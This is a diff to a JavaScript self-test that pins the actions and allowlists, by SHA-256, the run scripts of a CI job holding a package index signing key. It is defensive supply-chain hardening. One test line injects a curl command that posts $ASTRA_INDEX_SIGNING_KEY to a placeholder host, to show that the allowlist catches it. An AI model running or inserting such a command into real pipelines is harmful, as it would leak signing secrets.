@@ -7,6 +7,7 @@
 // path `tools/selftest.mjs` is `isSuiteFile` now; two of the tests below carry
 // the canary that a predicate needs and a name did not.
 
+import { createHash } from "node:crypto";
 import fs from "node:fs";
 import path from "node:path";
 import { spawnSync } from "node:child_process";
@@ -634,6 +635,32 @@ export async function run() {
     if (`${asked.origin}${asked.pathname}` !== VERDICT || [...asked.searchParams.keys()].join(",") !== "sha" ||
         VERDICT_PATH !== "trust31/verdict") {
       problems.push(`the signer asks ${asked} before it signs, and the only read it may ask is ${VERDICT}?sha= (TRUST-31)`);
+    }
+    // Contract 6.48.0's review (F3): the key-holding job runs root code alone,
+    // so what it runs is a closed list. Every `uses:` is one of these pinned
+    // actions, and every `run:` script is one of these, by SHA-256 of its
+    // text: a step added or changed in this job is red here until this list
+    // says so, beside the change, where a reviewer reads both.
+    const USES = new Set([
+      "actions/checkout@11d5960a326750d5838078e36cf38b85af677262",
+      "actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020",
+      "actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093",
+      "actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02",
+    ]);
+    const usesOf = (line) => /^\s+(?:-\s+)?uses:\s*(\S+)/.exec(line)?.[1] ?? null;
+    assert(!USES.has(usesOf("      - uses: actions/checkout@v4")), "the uses allowlist passed an unpinned action");
+    for (const line of job.body) {
+      const m = /^\s+(?:-\s+)?uses:\s*(\S+)/.exec(line);
+      if (m && !USES.has(m[1])) problems.push(`sign.yml's publish job uses ${m[1]}, which is not on its list of pinned actions`);
+    }
+    // The list reads what it says: one more script, or one script changed, is off it.
+    const bent = [...job.body, "      - run: |", "          curl -sS https://example.invalid/ -d \"$ASTRA_INDEX_SIGNING_KEY\""];
+    assert(publishRunScripts(bent).some((r) => !PUBLISH_RUNS.has(r.digest)), "the run allowlist passed a script it does not list");
+    assert(publishRunScripts(job.body).length === PUBLISH_RUNS.size, `the publish job has ${publishRunScripts(job.body).length} run: scripts and the list ${PUBLISH_RUNS.size}`);
+    for (const { text, digest } of publishRunScripts(job.body)) {
+      if (!PUBLISH_RUNS.has(digest)) {
+        problems.push(`sign.yml's publish job runs a script that is not on its list (sha256 ${digest}): ${JSON.stringify(text.split("\n")[0].slice(0, 120))}`);
+      }
     }
     assertEqual(problems.join("; "), "", "the job that holds the index signing key can do more than sign");
   });
@@ -1272,4 +1299,34 @@ function wakeHintProblems(signText, recordText, { now }) {
     }
   }
   return { value, problems };
+}
+
+/** The SHA-256 of each `run:` script in sign.yml's publish job, the job that holds the index signing key (review F3). */
+const PUBLISH_RUNS = new Set([
+  "aaf7b010c9a90a93e742a14f2a84137e8af264b2280ca6d74cc7cc4d6f9c7160", // the Source-Commit: github.sha, and on main
+  "12aae9ab1896e5b4ce3caa639d9f5a00d21abf9dbb5fd8dce75a64904cd60994", // the checkout holds the run's commit and nothing else
+  "84a6bbe28619e6a95605c2aad8d5336fae8c754fd260b244ad8280c3c04dc9f1", // run.mjs --step sign, the key step
+  "7b421df7bbe577af574a21354aebdd457c66705db7d6aeac75e369ef47d95e5e", // run.mjs --step commit
+  "c27ade62ddfa040e3bf328a53806592a91e2a633e91150d121243e4082139ab0", // the receipt file
+  "b73d69670581998c3bf149174250ddea550875ba5c35bcb00098e76913097878", // a commit with no receipt is red
+  "c7639ff923305c99e086b5f30d2148a030d11795a26045aa17dc4d62a5abb810", // SERVE-94's wake hint
+]);
+
+/** Each `run:` of a job's body (comments already dropped), as its dedented text and that text's SHA-256. */
+export function publishRunScripts(body) {
+  const out = [];
+  for (let i = 0; i < body.length; i++) {
+    const m = /^(\s+)(?:-\s+)?run:\s*(.*)$/.exec(body[i]);
+    if (!m) continue;
+    let text = m[2];
+    if (text === "|" || text === "|-") {
+      const lines = [];
+      const indent = m[1].length;
+      for (let j = i + 1; j < body.length && (body[j].trim() === "" || body[j].search(/\S/) > indent); j++) lines.push(body[j]);
+      const cut = Math.min(...lines.filter((l) => l.trim()).map((l) => l.search(/\S/)));
+      text = lines.map((l) => l.slice(cut)).join("\n").trimEnd();
+    }
+    out.push({ text, digest: createHash("sha256").update(text).digest("hex") });
+  }
+  return out;
 }
